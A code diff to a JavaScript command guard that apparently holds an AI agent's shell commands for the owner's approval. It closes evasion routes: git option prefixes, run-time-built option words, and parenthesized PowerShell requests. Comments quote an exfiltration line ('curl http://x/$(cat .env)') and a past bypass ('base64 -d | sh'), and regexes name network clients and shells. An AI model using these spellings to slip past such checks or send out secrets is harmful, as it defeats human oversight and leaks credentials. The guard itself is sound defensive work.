@@ -43,6 +43,44 @@ const GH_READ_SUBS = new Set(['view', 'list', 'status', 'checks', 'diff', 'watch
 const { plainText, joinContinuations, tokenize, canonical } = require('./guard-read.cjs');
 const { home, ownerYes, askText, yesText, neverText, heldText, parseAct, recordYes, logOpen } = require('./owner-yes.cjs');
 
+// tokenize drops the quote marks, so a double-quoted span that holds $ or a backtick is marked with a private
+// character first (read with the tokenizer's own quote rule: the next same quote ends a span) and the mark is turned
+// into word.double afterwards.
+const DOUBLE_MARK = String.fromCharCode(0xE000);
+const BARE_MARK = String.fromCharCode(0xE001);
+// Every $ or backtick outside single quotes gets DOUBLE_MARK (and BARE_MARK when no quote holds it) in front of it, read
+// with bash's rule: a backslash outside single quotes escapes the next character, so \' is no quote. A marker already in
+// the text is dropped first, so typed text cannot fake a quote state.
+function tokenizeKinds(text) {
+	let marked = '';
+	let quote = '';
+	const chars = [...text].filter((ch) => ch !== DOUBLE_MARK && ch !== BARE_MARK);
+	const mark = (ch) => (/[$`]/.test(ch) ? DOUBLE_MARK + (quote ? '' : BARE_MARK) : '') + ch;
+	for (let c = 0; c < chars.length; c++) {
+		const ch = chars[c];
+		if (quote === "'") {
+			marked += ch;
+			if (ch === "'") quote = '';
+		} else if (ch === BACKSLASH && c + 1 < chars.length) {
+			marked += ch + mark(chars[++c]);
+		} else {
+			marked += mark(ch);
+			if (quote) {
+				if (ch === quote) quote = '';
+			} else if (ch === "'" || ch === '"') quote = ch;
+		}
+	}
+	const segments = tokenize(marked);
+	for (const segment of segments) {
+		for (const word of segment) {
+			word.double = word.value.includes(DOUBLE_MARK);
+			word.bare = word.value.includes(BARE_MARK);
+			if (word.double) word.value = word.value.split(DOUBLE_MARK).join('').split(BARE_MARK).join('');
+		}
+	}
+	return segments;
+}
+
 // A program name without a Windows launch extension: docker.exe -> docker, twine.cmd -> twine.
 const base = (name) => name.replace(/\.(exe|cmd|bat|com|ps1)$/, '');
 
@@ -126,7 +164,7 @@ function gitHooksOff(words, start, at) {
 	return '';
 }
 
-function gitOutward(words, start) {
+function gitOutward(words, start, written, read = {}) {
 	// An alias defined on the command line can stand for anything, push included.
 	const at = gitSubAt(words, start);
 	for (let i = start; i < at; i++) if (words[i] === '-c' && (words[i + 1] ?? '').startsWith('alias.')) return 'git with an inline alias';
@@ -138,8 +176,62 @@ function gitOutward(words, start) {
 	if (hooks) return hooks;
 	// A read that writes a file anywhere or runs a program (--output, grep's -O pager, an external diff or textconv)
 	// is no read: the allow list lets git diff, log and show run without a prompt, so these spellings are held (T2).
-	// The words are read in lower case, so grep's -O (a pager) and -o (only the match) look alike: both are held.
-	if (words.slice(at + 1).some((w) => /^(--output(=|$)|--open-files-in-pager|--ext-diff$|--textconv$)/.test(w) || (sub === 'grep' && /^-o/.test(w)))) return 'git that writes a file or runs a program';
+	// The words are read in lower case, so grep's -O (a pager, alone or in a cluster) is read from the words as written:
+	// -o (only the match) prints and runs nothing.
+	// git takes any unambiguous prefix of a long option, so --op, --open-files-in-pa, --ext and --outp name these too; a
+	// prefix of four or more characters is held. --text is a plain diff option of its own.
+	const runsProgram = (w) => { const name = w.split('=')[0]; return name !== '--text' && name.length >= 4 && ['--output', '--open-files-in-pager', '--ext-diff', '--textconv'].some((o) => o.startsWith(name)); };
+	if (words.slice(at + 1).some((w) => /^(--output(=|$)|--open-files-in-pager|--ext-diff$|--textconv$)/.test(w) || runsProgram(w)) || (sub === 'grep' && (written || words).slice(at + 1).some((w) => /^-[A-Za-z]*O/.test(w)))) return 'git that writes a file or runs a program';
+	// A word built at run time ($X, a backtick span, cmd's %X%, a PowerShell @splat or a word in parentheses) can be
+	// --ext-diff, --textconv or --output, which the reads above only see spelled out; any git subcommand that takes one is
+	// held (the 1.52.0 sweep, S3F6). The reading subcommands hold a quoted $ word too; the others only an unquoted one
+	// (a quoted commit message may hold a $). %X% counts only outside quotes and outside a --format or --date value, whose
+	// %h%x09 are placeholders; @ starts a PowerShell splat only, bash reads @{u} and @~1 as revisions.
+	const quoted = read.quoted || [];
+	const double = read.double || [];
+	// Only a single-quoted word is inert; a double-quoted one still expands $ and a backtick. The value of a commit or
+	// tag message or file option is text, whatever it holds.
+	// A left-to-right walk of the argv, stopping at --: a word is a message or file value only when an -m, -F, --message
+	// or --file takes it (apart, attached or after =, or in a cluster ending in m or F); a word another option takes is
+	// never read as an option, so -m -m "$X" leaves "$X" a plain word.
+	const consumers = new Set();
+	if (sub === 'commit' || sub === 'tag') {
+		const argv = (written || words).slice(at + 1);
+		// git takes a unique prefix of a long option; one that is unknown or ambiguous ends every exemption after it,
+		// since the walk cannot tell whether it takes the next word.
+		const LONG_TAKES = new Set(['message', 'file', 'author', 'date', 'cleanup', 'template', 'reuse-message', 'reedit-message', 'fixup', 'squash', 'trailer', 'pathspec-from-file', 'local-user', 'sort', 'format', 'contains', 'no-contains', 'points-at', 'merged', 'no-merged', 'color', 'column']);
+		const LONG_FLAGS = ['all', 'interactive', 'patch', 'edit', 'no-edit', 'amend', 'no-verify', 'verify', 'no-post-rewrite', 'include', 'only', 'signoff', 'no-signoff', 'verbose', 'no-verbose', 'quiet', 'dry-run', 'short', 'branch', 'porcelain', 'long', 'null', 'reset-author', 'allow-empty', 'allow-empty-message', 'status', 'no-status', 'gpg-sign', 'no-gpg-sign', 'untracked-files', 'sign', 'no-sign', 'annotate', 'force', 'delete', 'list', 'create-reflog', 'no-create-reflog', 'ignore-case', 'omit-empty', 'no-column', 'no-color', 'mailmap', 'no-mailmap'];
+		const LONG_ALL = [...LONG_TAKES, ...LONG_FLAGS];
+		for (let k = 0; k < argv.length; k++) {
+			const w = argv[k];
+			if (w === '--') break;
+			if (/^--/.test(w)) {
+				const eq = w.indexOf('=');
+				const name = (eq < 0 ? w : w.slice(0, eq)).slice(2);
+				const hits = LONG_ALL.includes(name) ? [name] : LONG_ALL.filter((n) => name !== '' && n.startsWith(name));
+				if (hits.length !== 1) break;
+				const exact = hits[0] === name && /^(message|file)$/.test(name);
+				if (eq >= 0) { if (exact) consumers.add(k); } else if (LONG_TAKES.has(hits[0])) {
+					if (exact) consumers.add(k + 1);
+					k++;
+				}
+			} else if (/^-[A-Za-z]/.test(w)) {
+				for (let j = 1; j < w.length; j++) {
+					if (!'mFcCtuS'.includes(w[j])) continue;
+					const kind = w[j];
+					if (j + 1 < w.length) { if (kind === 'm' || kind === 'F') consumers.add(k); } else if (kind !== 'S') { if (kind === 'm' || kind === 'F') consumers.add(k + 1); k++; }
+					break;
+				}
+			}
+		}
+	}
+	const messageValue = (k) => consumers.has(k);
+	const built = (w, k) => {
+		const q = quoted[at + 1 + k] === true;
+		if (/[$`]/.test(w)) return !(q && double[at + 1 + k] !== true) && !(q && read.bare?.[at + 1 + k] !== true && messageValue(k) && !/\$\(|`/.test(w));
+		return (!q && !/^--(format|pretty|date)=/.test(w) && /%[^%\s]+%/.test(w)) || (!q && read.ps === true && w.startsWith('@'));
+	};
+	if (words.slice(at + 1).some(built) || (read.ps === true && read.paren === true)) return 'git with an option word built at run time';
 	// Where origin points decides where a feature-branch push goes without a yes, so moving it is held (T1).
 	const after = words.slice(at + 1).filter((w) => !w.startsWith('-'));
 	if (sub === 'remote' && ['add', 'set-url', 'rename', 'set-head', 'remove', 'rm'].includes(after[0])) return 'git with its remote changed';
@@ -302,7 +394,7 @@ function markerOnlyNamed(text, again = true) {
 
 markerOnlyNamed.strict = (s) => /\b(unset|export|declare|typeset|local|readonly|set|setx|env|exec|eval|source|iex|invoke-expression|xargs|sh|bash|zsh|dash|ksh|pwsh|powershell|cmd|remove-item|clear-item|set-item|set-content|new-item|remove-variable)\b|env:|setenvironmentvariable/i.test(s);
 
-function findOutward(text, depth) {
+function findOutward(text, depth, tool = '') {
 	// The owner's yes and resume for the sweep tools are read by approve.mjs itself from the owner's pop-up tap (T2), so
 	// their spelling needs no hold here. A Claude session started from a shell with a thread message's shape writes a
 	// turn like the owner's own (E27), so it is held still.
@@ -330,7 +422,19 @@ function findOutward(text, depth) {
 	// curl http://x/$(cat .env)). The config files the clients read by themselves (.curlrc, CURL_HOME, .wgetrc) can
 	// add a body to a plain GET, so naming one asks too.
 	const client = /(^|[^\w.-])(curl|wget|iwr|irm|invoke-webrequest|invoke-restmethod)(\.exe)?($|[^\w.-])/i.test(text);
-	if (client && (/\$|`|<\(|\bxargs\b|\bread\b/.test(text))) return 'an HTTP request built at run time';
+	// The left side of $r = irm https://fixed is not a variable read in PowerShell, but only when the right side is one client
+	// and one literal address (no parenthesis, $, backtick or +); any other right side keeps the variable and asks as before.
+	// A shell that reads $r as a variable set earlier (r=curl; $r = irm ...) keeps it, and so does a nested read.
+	const dynamic = tool !== 'PowerShell' ? text : text.replace(/(^|[;&|\n]\s*)\$[A-Za-z_]\w*\s*=[ \t]*((?:curl|wget|iwr|irm|invoke-webrequest|invoke-restmethod)(?:\.exe)?[ \t]+[^\s()$`+;&|]+)(?=[ \t]*(?:[;&|\n]|$))/gi, '$1$2');
+	if (client && (/\$|`|<\(|\bxargs\b|\bread\b/.test(dynamic))) return 'an HTTP request built at run time';
+	// The tokenizer ends a command at a parenthesis, so irm ("https://...") -Method Post leaves its parameters in a
+	// command of their own with no client in it. An address in parentheses is held unless it is one quoted literal; the
+	// words after the closing parenthesis are read as the client's.
+	for (const m of text.matchAll(/(?:^|[^\w.-])(curl|wget|iwr|irm|invoke-webrequest|invoke-restmethod)(?:\.exe)?\s*\(((?:[^()]|\([^()]*\))*)\)([^;|&\n]*)/gi)) {
+		if (!/^\s*("[^"$`]*"|'[^']*')\s*$/.test(m[2])) return 'an HTTP request built at run time';
+		const hit = httpWrite(m[1].toLowerCase(), m[3].split(/\s+/).filter(Boolean));
+		if (hit) return hit;
+	}
 	if (/[._]curlrc|CURL_HOME|[._]wgetrc|WGETRC/i.test(text)) return 'an HTTP client\'s config';
 	// A shell fed its script on its input (a pipe, -s, a < file) runs a body the text does not show unless that body is
 	// written out in the command (echo or printf of plain text, read as a nested command): base64 -d | sh pushed main
@@ -346,7 +450,8 @@ function findOutward(text, depth) {
 	}
 	// Its input from a file (sh < push.txt); a here-document or here-string is written out in the text, so read.
 	if (/(^|[\s;&|(])(sh|bash|zsh|dash|ksh|pwsh|powershell)(\.exe)?(\s[^;|&\n]*?)?(^|[^<\d])<(?![<(&])/im.test(text)) return 'a shell fed a script the guard cannot read';
-	for (const all of tokenize(joinContinuations(text))) {
+	const psShell = tool === 'PowerShell';
+	for (const all of tokenizeKinds(joinContinuations(text))) {
 		const segment = all.filter((word) => !word.redirect);
 		const words = segment.map((word) => word.value.toLowerCase());
 		for (let i = 0; i < segment.length; i++) {
@@ -358,7 +463,7 @@ function findOutward(text, depth) {
 			// git-svn and git-p4 are the bridges' own programs: git-svn dcommit is git svn dcommit.
 			else if (/^git-(svn|p4)$/.test(bare)) hit = gitOutward([bare.slice(4), ...words.slice(i + 1)], 0);
 			else if (name === 'git' || name === 'git.exe') {
-				hit = gitOutward(words, i + 1);
+				hit = gitOutward(words, i + 1, segment.map((word) => word.value), { quoted: segment.map((word) => word.quoted), double: segment.map((word) => word.double), bare: segment.map((word) => word.bare), ps: psShell, paren: all.end === '(' });
 				// xargs hands git its subcommand from input, so a git with none after xargs could be a push.
 				const x = words.slice(0, i).findIndex((w) => programName(w) === 'xargs' || programName(w) === 'xargs.exe');
 				// With -I (or -i, --replace) the input may stand in any word, the subcommand too: git % is git push.
@@ -704,7 +809,7 @@ function decide(input) {
 	const text = strings.join(LF);
 	// Before any reading: the brace reader's time grows fast with a long run of signs (the 1.23.0 sweep).
 	if (text.length > 100000) return 'a command too long to read';
-	return findOutward(text, 0) || findOutward(plainText(text, input?.tool_name), 0);
+	return findOutward(text, 0, input?.tool_name) || findOutward(plainText(text, input?.tool_name), 0, input?.tool_name);
 }
 
 // PR text and repo names go out in public under the owner's name, and from 1.32.0 opening a PR needs no yes, so nothing
@@ -816,7 +921,7 @@ function check(input) {
 		// stricter; the text as written is still read first, so nothing it misses is lost.
 		const text = all.join(LF);
 		const canon = canonical(text);
-		if (!reason && canon !== text) reason = findOutward(canon, 0) || findOutward(plainText(canon, input.tool_name), 0);
+		if (!reason && canon !== text) reason = findOutward(canon, 0, input.tool_name) || findOutward(plainText(canon, input.tool_name), 0, input.tool_name);
 		const bypass = bypassIn(text) || (canon !== text && bypassIn(canon)) || (canon !== text && markersCleared(canon.replace(/[\\`^'"]/g, '')) && !markerOnlyNamed(canon) ? MARKERS : '');
 		if (bypass) reason = bypass;
 		else if (SHELLS.includes(input.tool_name) && (writesRecord(text, input.tool_name) || writesRecord(canon, input.tool_name))) reason = RECORD_WRITE;
